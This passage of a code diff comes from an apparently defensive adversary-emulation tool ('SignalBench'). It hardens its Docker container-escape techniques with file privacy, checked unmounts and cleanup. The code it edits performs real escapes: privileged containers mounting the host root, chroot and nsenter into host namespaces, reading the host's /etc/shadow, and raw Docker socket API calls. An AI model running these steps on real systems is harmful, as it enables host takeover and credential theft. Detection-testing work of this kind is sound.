                         findings.push("[EXEC] docker network ls - SUCCESS".to_string());
                         let network_file = format!("{}/docker_networks.json", output_dir);
-                        if let Ok(mut f) = File::create(&network_file) {
+                        if let Ok(mut f) = private_file(&network_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(network_file);
                         }
@@ -773,11 +1399,22 @@ impl AttackTechnique for DockerSocketEscape {
                 }
             }
 
+            // An image this run has to pull is cleanup's to remove; one the
+            // host has under that name gets the name back if the pull moves it
+            if (attempt_pull || attempt_run) && docker_image_present("alpine:latest").await == Some(false) {
+                list_change(&mut artefacts, "docker_image:alpine:latest");
+            } else if attempt_pull {
+                if let Some(id) = docker_image_id(&["docker"], "alpine:latest").await {
+                    list_change(&mut artefacts, format!("docker_image_was:alpine:latest={id}"));
+                }
+            }
+
             // 6. docker pull alpine:latest - Attempt to pull image
             if attempt_pull {
                 info!("[T1611-SOCK] Executing: docker pull alpine:latest");
                 let docker_pull = Command::new("docker")
                     .args(["pull", "alpine:latest"])
+                    .limit(DOCKER_LIMIT)
                     .output()
                     .await;
 
@@ -820,10 +1457,11 @@ impl AttackTechnique for DockerSocketEscape {
                         "alpine:latest",
                         "sh", "-c",
                         &format!(
-                            "touch /host{} && echo 'SignalBench T1611-SOCK escape marker - created at '$(date) > /host{} && id",
-                            host_marker_path, host_marker_path
+                            "{} && id",
+                            marker_script(&format!("/host{host_marker_path}"), "SignalBench T1611-SOCK escape marker")
                         )
                     ])
+                    .limit(DOCKER_LIMIT)
                     .output()
                     .await;
 
@@ -868,12 +1506,17 @@ impl AttackTechnique for DockerSocketEscape {
                         "--privileged",
                         "-v",
                         "/:/host",
+                        // cat is looked up in the host's root, where the
+                        // image's own PATH starts with /usr/local
+                        "-e",
+                        &format!("PATH={OTHER_ROOT_PATH}"),
                         "alpine:latest",
                         "chroot",
                         "/host",
                         "cat",
                         "/etc/hostname",
                     ])
+                    .limit(DOCKER_LIMIT)
                     .output()
                     .await;
 
@@ -909,6 +1552,7 @@ impl AttackTechnique for DockerSocketEscape {
                             "cat",
                             &format!("/host{}", host_marker_path),
                         ])
+                        .limit(DOCKER_LIMIT)
                         .output()
                         .await;
 
@@ -931,7 +1575,7 @@ impl AttackTechnique for DockerSocketEscape {
                     info!(
                         "[T1611-SOCK] Verifying host filesystem access via docker run -v /:/host alpine cat /host/etc/shadow"
                     );
-                    let shadow_check = verify_command(
+                    let mut shadow_check = verify_command(
                         "T1611-SOCK",
                         "docker",
                         &[
@@ -947,7 +1591,12 @@ impl AttackTechnique for DockerSocketEscape {
                         |stdout| stdout.lines().any(|l| l.starts_with("root:")),
                     )
                     .await;
-                    log_verification("T1611-SOCK", &shadow_check, true);
+                    if shadow_check.verified {
+                        // the first line of the output is root's password hash
+                        shadow_check.evidence =
+                            "docker ok: the host's /etc/shadow was read (contents not shown)".to_string();
+                    }
+                    log_verification("T1611-SOCK", &shadow_check, Some("Host filesystem access"));
                     if shadow_check.verified {
                         findings.push(
                             "[VERIFIED] Host /etc/shadow read via privileged sibling container"
@@ -969,7 +1618,7 @@ impl AttackTechnique for DockerSocketEscape {
                             "host marker not created by privileged sibling container - skipping host filesystem read"
                                 .to_string(),
                     };
-                    log_verification("T1611-SOCK", &result, false);
+                    log_verification("T1611-SOCK", &result, None);
                     findings.push(format!("[UNVERIFIED] {}", result.evidence));
                 }
             } else {
@@ -982,7 +1631,7 @@ impl AttackTechnique for DockerSocketEscape {
                         "attempt_run=false - escape primitive was not exercised, host access not attempted"
                             .to_string(),
                 };
-                log_verification("T1611-SOCK", &result, false);
+                log_verification("T1611-SOCK", &result, None);
                 findings.push(format!("[UNVERIFIED] {}", result.evidence));
             }
 
@@ -1004,7 +1653,7 @@ impl AttackTechnique for DockerSocketEscape {
                                 findings
                                     .push(format!("[EXEC] docker inspect {} - SUCCESS", first_id));
                                 let inspect_file = format!("{}/docker_inspect.json", output_dir);
-                                if let Ok(mut f) = File::create(&inspect_file) {
+                                if let Ok(mut f) = private_file(&inspect_file) {
                                     let _ = f.write_all(inspect_output.stdout.as_slice());
                                     artefacts.push(inspect_file);
                                 }
@@ -1053,7 +1702,7 @@ impl AttackTechnique for DockerSocketEscape {
                     if output.status.success() {
                         findings.push("[API] curl /version - SUCCESS".to_string());
                         let version_file = format!("{}/api_version.json", output_dir);
-                        if let Ok(mut f) = File::create(&version_file) {
+                        if let Ok(mut f) = private_file(&version_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(version_file);
                         }
@@ -1078,7 +1727,7 @@ impl AttackTechnique for DockerSocketEscape {
                     if output.status.success() {
                         findings.push("[API] curl /containers/json - SUCCESS".to_string());
                         let containers_file = format!("{}/api_containers.json", output_dir);
-                        if let Ok(mut f) = File::create(&containers_file) {
+                        if let Ok(mut f) = private_file(&containers_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(containers_file);
                         }
@@ -1103,7 +1752,7 @@ impl AttackTechnique for DockerSocketEscape {
                     if output.status.success() {
                         findings.push("[API] curl /images/json - SUCCESS".to_string());
                         let images_file = format!("{}/api_images.json", output_dir);
-                        if let Ok(mut f) = File::create(&images_file) {
+                        if let Ok(mut f) = private_file(&images_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(images_file);
                         }
@@ -1129,7 +1778,7 @@ impl AttackTechnique for DockerSocketEscape {
                         findings
                             .push("[API] curl /info - SUCCESS (system info exposed)".to_string());
                         let info_file = format!("{}/api_info.json", output_dir);
-                        if let Ok(mut f) = File::create(&info_file) {
+                        if let Ok(mut f) = private_file(&info_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(info_file);
                         }
@@ -1149,6 +1798,8 @@ impl AttackTechnique for DockerSocketEscape {
                     "[T1611-SOCK] Executing: curl POST /containers/create (Unit42 attack pattern)"
                 );
                 debug!("[T1611-SOCK] Container config: {}", container_config);
+                // Removed below; cleanup makes sure of it
+                artefacts.push(format!("api_container:{socket_path}"));
 
                 let create_output = Command::new("curl")
                     .args([
@@ -1199,7 +1850,7 @@ impl AttackTechnique for DockerSocketEscape {
 
                             // Save create response
                             let create_file = format!("{}/api_containers_create.json", output_dir);
-                            if let Ok(mut f) = File::create(&create_file) {
+                            if let Ok(mut f) = private_file(&create_file) {
                                 let _ = f.write_all(output.stdout.as_slice());
                                 artefacts.push(create_file);
                             }
@@ -1369,13 +2020,13 @@ impl AttackTechnique for DockerSocketEscape {
 
                 // socat to Docker socket (alternative access method)
                 debug!("[T1611-SOCK] Executing: socat to Docker socket");
-                let socat_output = Command::new("bash")
-                    .args(["-c", &format!(
-                        "echo -e 'GET /version HTTP/1.0\\r\\n\\r\\n' | socat - UNIX-CONNECT:{} 2>/dev/null | head -20",
-                        socket_path
-                    )])
-                    .output()
-                    .await;
+                let socat_output = match socat_line(&socket_path) {
+                    Some(line) => Command::new("bash").args(["-c", &line]).output().await,
+                    None => {
+                        findings.push(format!("[EXEC] socat - not run: {socket_path:?} is not a plain path"));
+                        Err(std::io::Error::other("not a plain path"))
+                    }
+                };
 
                 if let Ok(output) = socat_output {
                     if output.status.success() {
@@ -1403,7 +2054,8 @@ impl AttackTechnique for DockerSocketEscape {
 
             // Write escape script with all commands (for detection telemetry)
             let script_file = format!("{}/escape_commands.sh", output_dir);
-            if let Ok(mut f) = File::create(&script_file) {
+            if let Ok(mut f) = private_file(&script_file) {
+                let socket = shell_line(&[&socket_path]);
                 let script_content = format!(
                     r#"#!/bin/bash
 # SignalBench T1611-SOCK - Docker Socket Escape Commands
@@ -1424,12 +2076,13 @@ curl --unix-socket {} http://localhost/info
 
 # Privileged container escape attempt
 docker run --rm --privileged --pid=host --net=host -v /:/host alpine:latest id
-docker run --rm --privileged -v /:/host alpine:latest chroot /host cat /etc/hostname
+docker run --rm --privileged -v /:/host -e PATH={} alpine:latest chroot /host cat /etc/hostname
 
 # Alternative socket access
-echo -e 'GET /version HTTP/1.0\r\n\r\n' | socat - UNIX-CONNECT:{}
+echo -e 'GET /version HTTP/1.0\r\n\r\n' | socat - {}
 "#,
-                    socket_path, socket_path, socket_path, socket_path, socket_path
+                    socket, socket, socket, socket, OTHER_ROOT_PATH,
+                    shell_line(&[&format!("UNIX-CONNECT:{socket_path}")])
                 );
                 let _ = f.write_all(script_content.as_bytes());
                 artefacts.push(script_file);
@@ -1437,7 +2090,7 @@ echo -e 'GET /version HTTP/1.0\r\n\r\n' | socat - UNIX-CONNECT:{}
 
             // Write findings report
             let report_file = format!("{}/socket_escape_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let report = format!(
                     "SignalBench T1611-SOCK - Docker Socket Escape Report\n{}\n\nContainer Environment:\n  Is Container: {}\n  Runtime: {:?}\n  Container ID: {:?}\n  Hostname: {:?}\n\nFindings:\n{}\n",
                     "=".repeat(50),
@@ -1469,6 +2122,21 @@ echo -e 'GET /version HTTP/1.0\r\n\r\n' | socat - UNIX-CONNECT:{}
                     findings.len()
                 )
             };
+            let message = host_qualified_verdict(
+                detect_container_environment_with_prefix("T1611-SOCK").is_container,
+                message,
+            );
+            // No docker CLI and no socket: every docker exec above hit ENOENT and
+            // no process ran (val110 PKC-16), so this is unavailable, not executed.
+            let message = if !docker_cli && !socket_exists && !force_mode {
+                format!(
+                    "[UNAVAILABLE] No docker CLI and no Docker socket at {} - Docker socket escape not applicable ({} checks recorded)",
+                    socket_path,
+                    findings.len()
+                )
+            } else {
+                message
+            };
 
             info!("[T1611-SOCK] Technique complete: {}", message);
 
@@ -1489,67 +2157,45 @@ echo -e 'GET /version HTTP/1.0\r\n\r\n' | socat - UNIX-CONNECT:{}
                 artefacts.len()
             );
 
+            let mut problems: Vec<String> = Vec::new();
             for artefact in artefacts {
-                // Special handling for host marker files created via docker
-                if artefact == "/tmp/signalbench_escape_marker" {
-                    debug!("[T1611-SOCK] Removing host marker file via docker");
-                    // Remove the marker file via a privileged container
-                    let cleanup_result = Command::new("docker")
-                        .args([
-                            "run",
-                            "--rm",
-                            "-v",
-                            "/:/host",
-                            "alpine:latest",
-                            "rm",
-                            "-f",
-                            "/host/tmp/signalbench_escape_marker",
-                        ])
-                        .output()
-                        .await;
-
-                    match cleanup_result {
-                        Ok(output) => {
-                            if output.status.success() {
-                                info!("[T1611-SOCK] Removed host marker file: {}", artefact);
-                            } else {
-                                // Fallback: try local removal (if running on host)
-                                if let Err(e) = fs::remove_file(artefact) {
-                                    warn!(
-                                        "[T1611-SOCK] Failed to remove host marker {}: {}",
-                                        artefact, e
-                                    );
-                                }
-                            }
-                        }
-                        Err(_) => {
-                            // Fallback: try local removal
-                            if let Err(e) = fs::remove_file(artefact) {
-                                debug!(
-                                    "[T1611-SOCK] Could not remove host marker {}: {}",
-                                    artefact, e
-                                );
-                            }
-                        }
+                let removed = if artefact == "/tmp/signalbench_escape_marker" {
+                    // On the host: through a container, as it was made
+                    let how = ["docker", "run", "--rm", "-v", "/:/host", "alpine:latest"];
+                    let in_container = "/host/tmp/signalbench_escape_marker";
+                    match remove_host_marker("[T1611-SOCK]", &how, in_container).await {
+                        Err(_) if is_own_file(artefact) => remove_artifacts(&[artefact]),
+                        other => other,
                     }
+                } else if let Some(socket) = artefact.strip_prefix("api_container:") {
+                    remove_api_container(socket).await
+                } else if artefact.starts_with("docker_image") {
+                    continue; // last, below: the marker's removal runs it
+                } else {
+                    remove_artifacts(&[artefact])
+                };
+                if let Err(e) = removed {
+                    warn!("[T1611-SOCK] {e}");
+                    problems.push(e);
+                }
+            }
+            for artefact in artefacts {
+                let undone = if let Some(image) = artefact.strip_prefix("docker_image:") {
+                    remove_pulled_image(image).await
+                } else if let Some((image, id)) =
+                    artefact.strip_prefix("docker_image_was:").and_then(|r| r.split_once('='))
+                {
+                    restore_image_tag(&["docker"], image, id).await
+                } else {
                     continue;
+                };
+                if let Err(e) = undone {
+                    warn!("[T1611-SOCK] {e}");
+                    problems.push(e);
                 }
-
-                let path = Path::new(artefact);
-                if path.is_dir() {
-                    debug!("[T1611-SOCK] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1611-SOCK] Failed to remove directory {}: {}",
-                            artefact, e
-                        );
-                    }
-                } else if path.is_file() {
-                    debug!("[T1611-SOCK] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-SOCK] Failed to remove file {}: {}", artefact, e);
-                    }
-                }
+            }
+            if !problems.is_empty() {
+                return Err(format!("[T1611-SOCK] Cleanup incomplete: {}", problems.join("; ")));
             }
 
             info!("[T1611-SOCK] Cleanup complete");
@@ -1597,6 +2243,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -1668,11 +2315,8 @@ impl AttackTechnique for PrivilegedContainerEscape {
 
             // Create output directory
             debug!("[T1611-PRIV] Creating output directory");
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-PRIV] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-PRIV]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             // Create test mount directory
             let mount_dir = format!("{}/mnt_test", output_dir);
@@ -1740,10 +2384,19 @@ impl AttackTechnique for PrivilegedContainerEscape {
                                  has_capability(&caps, CAP_SYS_MODULE));
 
             if is_privileged {
-                findings.push(
-                    "[CRITICAL] Container appears to be running with --privileged flag".to_string(),
-                );
-                info!("[T1611-PRIV] [CRITICAL] Privileged container detected");
+                if detect_container_environment_with_prefix("T1611-PRIV").is_container {
+                    findings.push(
+                        "[CRITICAL] Container appears to be running with --privileged flag"
+                            .to_string(),
+                    );
+                    info!("[T1611-PRIV] [CRITICAL] Privileged container detected");
+                } else {
+                    findings.push(
+                        "[INFO] Full dangerous capability set - host, not a container (--privileged verdict not applicable)"
+                            .to_string(),
+                    );
+                    info!("[T1611-PRIV] Full dangerous capability set on a host (not a container)");
+                }
             }
 
             // =========================================================
@@ -1760,7 +2413,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
                     if output.status.success() {
                         findings.push("[EXEC] capsh --print - SUCCESS".to_string());
                         let capsh_file = format!("{}/capsh_print.txt", output_dir);
-                        if let Ok(mut f) = File::create(&capsh_file) {
+                        if let Ok(mut f) = private_file(&capsh_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(capsh_file);
                         }
@@ -1784,7 +2437,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
                         findings
                             .push("[EXEC] fdisk -l - SUCCESS (disk layout exposed)".to_string());
                         let fdisk_file = format!("{}/fdisk_output.txt", output_dir);
-                        if let Ok(mut f) = File::create(&fdisk_file) {
+                        if let Ok(mut f) = private_file(&fdisk_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(fdisk_file);
                         }
@@ -1810,7 +2463,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
                     if output.status.success() {
                         findings.push("[EXEC] lsblk -a - SUCCESS".to_string());
                         let lsblk_file = format!("{}/lsblk_output.txt", output_dir);
-                        if let Ok(mut f) = File::create(&lsblk_file) {
+                        if let Ok(mut f) = private_file(&lsblk_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(lsblk_file);
                         }
@@ -1833,7 +2486,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
                     if output.status.success() {
                         findings.push("[EXEC] blkid - SUCCESS (device UUIDs exposed)".to_string());
                         let blkid_file = format!("{}/blkid_output.txt", output_dir);
-                        if let Ok(mut f) = File::create(&blkid_file) {
+                        if let Ok(mut f) = private_file(&blkid_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(blkid_file);
                         }
@@ -1855,7 +2508,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
                     if output.status.success() || !output.stdout.is_empty() {
                         findings.push("[EXEC] getcap -r /usr - SUCCESS".to_string());
                         let getcap_file = format!("{}/getcap_output.txt", output_dir);
-                        if let Ok(mut f) = File::create(&getcap_file) {
+                        if let Ok(mut f) = private_file(&getcap_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(getcap_file);
                         }
@@ -1907,8 +2560,11 @@ impl AttackTechnique for PrivilegedContainerEscape {
                                 "[CRITICAL] mount -t tmpfs - SUCCESS (can mount filesystems!)"
                                     .to_string(),
                             );
-                            // Unmount after success
-                            let _ = Command::new("umount").args([&mount_dir]).output().await;
+                            // Unmount after success, and check it (val110 PKC-07)
+                            if let Err(e) = unmount_checked("[T1611-PRIV]", &mount_dir).await {
+                                warn!("[T1611-PRIV] {e}");
+                                findings.push(format!("[WARNING] {e}"));
+                            }
                         } else {
                             findings.push(format!(
                                 "[EXEC] mount -t tmpfs - BLOCKED: {}",
@@ -1946,8 +2602,11 @@ impl AttackTechnique for PrivilegedContainerEscape {
                                     );
                                 }
                             }
-                            // Unmount after success
-                            let _ = Command::new("umount").args([&mount_dir]).output().await;
+                            // Unmount after success, and check it (val110 PKC-07)
+                            if let Err(e) = unmount_checked("[T1611-PRIV]", &mount_dir).await {
+                                warn!("[T1611-PRIV] {e}");
+                                findings.push(format!("[WARNING] {e}"));
+                            }
                         } else {
                             findings.push(format!(
                                 "[EXEC] mount --bind / - BLOCKED: {}",
@@ -2000,6 +2659,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
                 // 10. nsenter --target 1 - Escape to host namespaces
                 info!("[T1611-PRIV] Executing: nsenter --target 1 --mount --uts --ipc --net --pid -- id");
                 let nsenter_output = Command::new("nsenter")
+                    .env("PATH", OTHER_ROOT_PATH)
                     .args([
                         "--target", "1", "--mount", "--uts", "--ipc", "--net", "--pid", "--", "id",
                     ])
@@ -2034,11 +2694,10 @@ impl AttackTechnique for PrivilegedContainerEscape {
                 // 10b. If nsenter succeeded, create a marker file on the host to prove escape
                 if nsenter_succeeded {
                     info!("[T1611-PRIV] Creating host marker file via nsenter");
-                    let marker_cmd = format!(
-                        "touch {} && echo 'SignalBench T1611-PRIV escape marker - created at '$(date) > {}",
-                        host_marker_path, host_marker_path
-                    );
+                    let marker_cmd = marker_script(host_marker_path, "SignalBench T1611-PRIV escape marker");
+                    let mut marker_made = false;
                     let marker_output = Command::new("nsenter")
+                        .env("PATH", OTHER_ROOT_PATH)
                         .args([
                             "--target",
                             "1",
@@ -2067,6 +2726,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
                                         .to_string(),
                                 );
                                 artefacts.push(host_marker_path.to_string());
+                                marker_made = true;
                                 info!("[T1611-PRIV] [CRITICAL] Marker file created on host via nsenter");
                             } else {
                                 let stderr = String::from_utf8_lossy(&output.stderr);
@@ -2081,20 +2741,23 @@ impl AttackTechnique for PrivilegedContainerEscape {
                         }
                     }
 
-                    // Verify marker file exists
-                    let verify_output = Command::new("nsenter")
-                        .args(["--target", "1", "--mount", "--", "cat", host_marker_path])
-                        .output()
-                        .await;
+                    // Verify marker file exists (only one the run made is read)
+                    if marker_made {
+                        let verify_output = Command::new("nsenter")
+                            .env("PATH", OTHER_ROOT_PATH)
+                            .args(["--target", "1", "--mount", "--", "cat", host_marker_path])
+                            .output()
+                            .await;
 
-                    if let Ok(output) = verify_output {
-                        if output.status.success() {
-                            let content = String::from_utf8_lossy(&output.stdout);
-                            findings.push(format!(
-                                "[VERIFIED] Host marker content: {}",
-                                content.trim()
-                            ));
-                            debug!("[T1611-PRIV] Marker file verified on host");
+                        if let Ok(output) = verify_output {
+                            if output.status.success() {
+                                let content = String::from_utf8_lossy(&output.stdout);
+                                findings.push(format!(
+                                    "[VERIFIED] Host marker content: {}",
+                                    content.trim()
+                                ));
+                                debug!("[T1611-PRIV] Marker file verified on host");
+                            }
                         }
                     }
                 }
@@ -2142,13 +2805,17 @@ impl AttackTechnique for PrivilegedContainerEscape {
                 .await;
                 if comm_check.verified {
                     let evidence = comm_check.evidence.clone();
-                    log_verification("T1611-PRIV", &comm_check, true);
+                    log_verification(
+                        "T1611-PRIV",
+                        &comm_check,
+                        if_escaped("T1611-PRIV", "Host PID namespace access"),
+                    );
                     findings.push(format!(
                         "[VERIFIED] Host /proc/1/comm via nsenter matches host init: {}",
                         evidence
                     ));
                 } else {
-                    log_verification("T1611-PRIV", &comm_check, false);
+                    log_verification("T1611-PRIV", &comm_check, None);
                     findings.push(format!(
                         "[UNVERIFIED] Host /proc/1/comm via nsenter did not match host init: {}",
                         comm_check.evidence
@@ -2162,6 +2829,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
                         ns_type
                     );
                     let ns_output = Command::new("nsenter")
+                        .env("PATH", OTHER_ROOT_PATH)
                         .args(["--target", "1", ns_type, "--", "cat", "/etc/hostname"])
                         .output()
                         .await;
@@ -2181,7 +2849,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
 
             // Write capabilities dump
             let caps_file = format!("{}/capabilities.txt", output_dir);
-            if let Ok(mut f) = File::create(&caps_file) {
+            if let Ok(mut f) = private_file(&caps_file) {
                 let caps_dump = format!(
                     "Linux Capabilities Dump\n{}\nCapEff: 0x{:016x}\nCapPrm: 0x{:016x}\nCapInh: 0x{:016x}\nCapBnd: 0x{:016x}\nCapAmb: 0x{:016x}\n\nDangerous Capabilities Present:\n{}\n",
                     "=".repeat(30),
@@ -2198,7 +2866,7 @@ impl AttackTechnique for PrivilegedContainerEscape {
 
             // Write findings report
             let report_file = format!("{}/privileged_escape_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let container_env = detect_container_environment_with_prefix("T1611-PRIV");
                 let report = format!(
                     "SignalBench T1611-PRIV - Privileged Container Escape Report\n{}\n\nContainer Environment:\n  Is Container: {}\n  Runtime: {:?}\n  Privileged Mode: {}\n\nFindings:\n{}\n",
@@ -2221,6 +2889,10 @@ impl AttackTechnique for PrivilegedContainerEscape {
             } else {
                 "No privileged container escape vectors detected - container appears properly restricted".to_string()
             };
+            let message = host_qualified_verdict(
+                detect_container_environment_with_prefix("T1611-PRIV").is_container,
+                message,
+            );
 
             info!("[T1611-PRIV] Technique complete: {}", message);
 
@@ -2240,61 +2912,24 @@ impl AttackTechnique for PrivilegedContainerEscape {
                 "[T1611-PRIV] Starting cleanup of {} artefacts",
                 artefacts.len()
             );
+            let mut errors: Vec<String> = Vec::new();
 
             for artefact in artefacts {
-                // Special handling for host marker files created via nsenter
-                if artefact == "/tmp/signalbench_priv_escape_marker" {
-                    debug!("[T1611-PRIV] Removing host marker file via nsenter");
-                    // Remove the marker file via nsenter into host namespace
-                    let cleanup_result = Command::new("nsenter")
-                        .args(["--target", "1", "--mount", "--", "rm", "-f", artefact])
-                        .output()
-                        .await;
-
-                    match cleanup_result {
-                        Ok(output) => {
-                            if output.status.success() {
-                                info!("[T1611-PRIV] Removed host marker file: {}", artefact);
-                            } else {
-                                // Fallback: try local removal (if running on host)
-                                if let Err(e) = fs::remove_file(artefact) {
-                                    warn!(
-                                        "[T1611-PRIV] Failed to remove host marker {}: {}",
-                                        artefact, e
-                                    );
-                                }
-                            }
-                        }
-                        Err(_) => {
-                            // Fallback: try local removal
-                            if let Err(e) = fs::remove_file(artefact) {
-                                debug!(
-                                    "[T1611-PRIV] Could not remove host marker {}: {}",
-                                    artefact, e
-                                );
-                            }
-                        }
-                    }
-                    continue;
-                }
-
-                let path = Path::new(artefact);
-                if path.is_dir() {
-                    debug!("[T1611-PRIV] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1611-PRIV] Failed to remove directory {}: {}",
-                            artefact, e
-                        );
-                    }
-                } else if path.is_file() {
-                    debug!("[T1611-PRIV] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-PRIV] Failed to remove file {}: {}", artefact, e);
-                    }
+                let removed = if artefact == "/tmp/signalbench_priv_escape_marker" {
+                    let how = ["nsenter", "--target", "1", "--mount", "--"];
+                    remove_host_marker("[T1611-PRIV]", &how, artefact).await
+                } else {
+                    remove_artifacts(&[artefact])
+                };
+                if let Err(e) = removed {
+                    warn!("[T1611-PRIV] {e}");
+                    errors.push(e);
                 }
             }
 
+            if !errors.is_empty() {
+                return Err(format!("[T1611-PRIV] Cleanup incomplete: {}", errors.join("; ")));
+            }
             info!("[T1611-PRIV] Cleanup complete");
             Ok(())
         })
@@ -2340,6 +2975,7 @@ impl AttackTechnique for SensitiveMountEscape {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -2402,11 +3038,8 @@ impl AttackTechnique for SensitiveMountEscape {
 
             // Create output directory
             debug!("[T1611-MOUNT] Creating output directory");
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-MOUNT] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-MOUNT]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             // =========================================================
             // Execute commands for telemetry
@@ -2424,7 +3057,7 @@ impl AttackTechnique for SensitiveMountEscape {
                     if output.status.success() {
                         findings.push("[EXEC] findmnt --all - SUCCESS".to_string());
                         let findmnt_file = format!("{}/findmnt_output.txt", output_dir);
-                        if let Ok(mut f) = File::create(&findmnt_file) {
+                        if let Ok(mut f) = private_file(&findmnt_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(findmnt_file);
                         }
@@ -2444,7 +3077,7 @@ impl AttackTechnique for SensitiveMountEscape {
                     if output.status.success() {
                         findings.push("[EXEC] df -h - SUCCESS".to_string());
                         let df_file = format!("{}/df_output.txt", output_dir);
-                        if let Ok(mut f) = File::create(&df_file) {
+                        if let Ok(mut f) = private_file(&df_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(df_file);
                         }
@@ -2464,7 +3097,7 @@ impl AttackTechnique for SensitiveMountEscape {
                     if output.status.success() {
                         findings.push("[EXEC] mount - SUCCESS".to_string());
                         let mount_file = format!("{}/mount_output.txt", output_dir);
-                        if let Ok(mut f) = File::create(&mount_file) {
+                        if let Ok(mut f) = private_file(&mount_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(mount_file);
                         }
@@ -2544,7 +3177,7 @@ impl AttackTechnique for SensitiveMountEscape {
                                 // Save to output
                                 let safe_name = file.replace("/", "_");
                                 let cat_file = format!("{}/cat{}.txt", output_dir, safe_name);
-                                if let Ok(mut f) = File::create(&cat_file) {
+                                if let Ok(mut f) = private_file(&cat_file) {
                                     let _ = f.write_all(output.stdout.as_slice());
                                     artefacts.push(cat_file);
                                 }
@@ -2573,7 +3206,7 @@ impl AttackTechnique for SensitiveMountEscape {
                             findings.push(format!("[EXEC] ls -la {} - SUCCESS", dir));
                             let safe_name = dir.replace("/", "_");
                             let ls_file = format!("{}/ls{}.txt", output_dir, safe_name);
-                            if let Ok(mut f) = File::create(&ls_file) {
+                            if let Ok(mut f) = private_file(&ls_file) {
                                 let _ = f.write_all(output.stdout.as_slice());
                                 artefacts.push(ls_file);
                             }
@@ -2596,25 +3229,8 @@ impl AttackTechnique for SensitiveMountEscape {
 
                 for path in &write_paths {
                     info!("[T1611-MOUNT] Executing: touch {}", path);
-                    let touch_output = Command::new("touch").args([*path]).output().await;
-
-                    match touch_output {
-                        Ok(output) => {
-                            if output.status.success() {
-                                findings.push(format!(
-                                    "[CRITICAL] touch {} - SUCCESS (writable!)",
-                                    path
-                                ));
-                                // Clean up
-                                let _ = Command::new("rm").args(["-f", *path]).output().await;
-                            } else {
-                                findings.push(format!("[EXEC] touch {} - BLOCKED", path));
-                            }
-                        }
-                        Err(e) => {
-                            findings.push(format!("[EXEC] touch {} - ERROR: {}", path, e));
-                        }
-                    }
+                    let (_, finding) = touch_test(path).await;
+                    findings.push(finding);
                 }
 
                 // Attempt mount --bind
@@ -2661,11 +3277,9 @@ impl AttackTechnique for SensitiveMountEscape {
                 let host_marker_path: &str = "/tmp/signalbench_mount_escape_marker";
                 if bind_succeeded {
                     info!("[T1611-MOUNT] Creating host marker file via chroot into bind mount");
-                    let marker_cmd = format!(
-                        "touch {} && echo 'SignalBench T1611-MOUNT escape marker - created at '$(date) > {}",
-                        host_marker_path, host_marker_path
-                    );
+                    let marker_cmd = marker_script(host_marker_path, "SignalBench T1611-MOUNT escape marker");
                     let chroot_marker = Command::new("chroot")
+                        .env("PATH", OTHER_ROOT_PATH)
                         .args([&bind_target, "sh", "-c", &marker_cmd])
                         .output()
                         .await;
@@ -2731,7 +3345,11 @@ impl AttackTechnique for SensitiveMountEscape {
                         )
                         .await
                     };
-                    log_verification("T1611-MOUNT", &id_check, true);
+                    log_verification(
+                        "T1611-MOUNT",
+                        &id_check,
+                        if_escaped("T1611-MOUNT", "Host filesystem access"),
+                    );
                     if id_check.verified {
                         findings.push(format!(
                             "[VERIFIED] chroot {} /etc/machine-id differs from container (host root reached): {}",
@@ -2744,23 +3362,33 @@ impl AttackTechnique for SensitiveMountEscape {
                         ));
                     }
 
-                    // Cleanup: unmount bind mount
-                    let _ = Command::new("umount").args([&bind_target]).output().await;
+                    // Cleanup: unmount bind mount, and check it (val110 PKC-07:
+                    // a bind of / left under the output dir was deleted
+                    // through by the next cleanup's remove_dir_all)
+                    if let Err(e) = unmount_checked("[T1611-MOUNT]", &bind_target).await {
+                        warn!("[T1611-MOUNT] {e}");
+                        findings.push(format!("[WARNING] {e}"));
+                    }
                 }
 
                 // Also try chroot escape if /host mount exists (common Docker pattern)
-                if Path::new("/host").exists() {
